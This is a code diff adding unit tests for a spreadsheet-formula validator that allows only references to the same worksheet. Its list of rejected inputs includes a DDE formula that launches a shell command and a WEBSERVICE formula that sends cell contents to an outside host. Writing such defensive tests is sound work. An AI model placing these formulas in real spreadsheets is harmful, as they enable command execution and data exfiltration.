@@ -1,5 +1,6 @@
 import { describe, expect, it } from 'vitest';
 import {
+  isSameSheetFormula,
   isFormulaCell,
   MAX_SPREADSHEET_COLUMNS,
   MAX_SPREADSHEET_FORMULA_LENGTH,
@@ -125,5 +126,52 @@ describe('isFormulaCell', () => {
     expect(isFormulaCell('=SUM(A1:A2)')).toBe(true);
     expect(isFormulaCell('a = b')).toBe(false);
     expect(isFormulaCell(2)).toBe(false);
+  });
+});
+
+describe('isSameSheetFormula', () => {
+  it.each([
+    '=SUM(A1:A9)',
+    '=$B$2*2',
+    '=SUM(A:A)/COUNT(B2:B9)',
+    '=IF(B2>40,"Overview!B2","it\'s [fine]")',
+    '="Say ""WEBSERVICE"" here"&A1',
+    '=_xlfn.XLOOKUP(A2,B2:B9,C2:C9)',
+    '=_xlfn._xlws.FILTER(A2:A9,B2:B9>0)',
+    '=TRUE',
+    '=A1#',
+    '=A1*1E6+B2*1.5E-3+.5e+2',
+  ])('allows %s, which stays on its worksheet', (formula) => {
+    expect(isSameSheetFormula(formula)).toBe(true);
+  });
+
+  it.each([
+    ['another sheet', '=Overview!B2'],
+    ['a sheet named like a cell', '=Q1!B2'],
+    ['a quoted sheet named like a cell', "='A1'!B2"],
+    ['a 3D range', '=SUM(Salaries:Overview!B2)'],
+    ['a table', '=SUM(Budget[Amount])'],
+    ['a defined name', '=TotalPay*2'],
+    ['a LET name', '=LET(x,A1,x*2)'],
+    ['a quoted sheet', "='Q1 Plan'!B2"],
+    ['a quote inside a quoted sheet', '=\'a"b\'!A1&WEBSERVICE(A2)&"c"'],
+    ['another workbook', '=[1]Sheet1!A1'],
+    ['a DDE link', "=cmd|' /C calc'!A0"],
+    ['the web', '=WEBSERVICE("https://example.com/?q="&A1)'],
+    ['the web with prefixes', '=_xlfn._xlws.WEBSERVICE(A1)'],
+    ['a function passed as a value', '=MAP(A1:A3,WEBSERVICE)'],
+    ['an indirect reference', '=INDIRECT("B2")'],
+    ['an OLAP cube', '=CUBEVALUE("Sales",A1)'],
+    ['an unclosed string', '="unclosed&A1'],
+    ['no leading =', 'SUM(A1)'],
+    ['a named LAMBDA', '=TaxRate(A1)'],
+    ['an unknown function', '=MYADDIN.FETCH(A1)'],
+    ['a user-defined function', '=_xludf.SUM(A1)'],
+    ['a lambda parameter', '=_xlpm.SUM(A1)'],
+    ['a name beyond the last column', '=ZZZ1*2'],
+    ['a name beyond the last row', '=A1048577*2'],
+    ['a non-ASCII name', '=Ü*2'],
+  ])('refuses %s', (_case, formula) => {
+    expect(isSameSheetFormula(formula)).toBe(false);
   });
 });
